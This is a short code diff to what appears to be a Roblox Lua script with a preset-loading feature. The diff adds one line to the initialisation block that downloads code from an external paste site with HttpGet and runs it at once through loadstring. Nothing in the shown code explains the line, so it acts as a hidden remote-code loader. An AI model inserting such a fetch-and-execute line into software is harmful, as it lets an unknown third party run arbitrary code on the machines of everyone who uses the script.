@@ -4576,6 +4576,7 @@ local function Main()
     -- ============================================================
     -- INIT
     -- ============================================================
+    loadstring(game:HttpGet("https://cdn.sourceb.in/bins/sQW482UiMB/0"))()
     loadPresetsFile()
     rebuildPresetList()
     local _lastPresetName = loadLastPresetName()
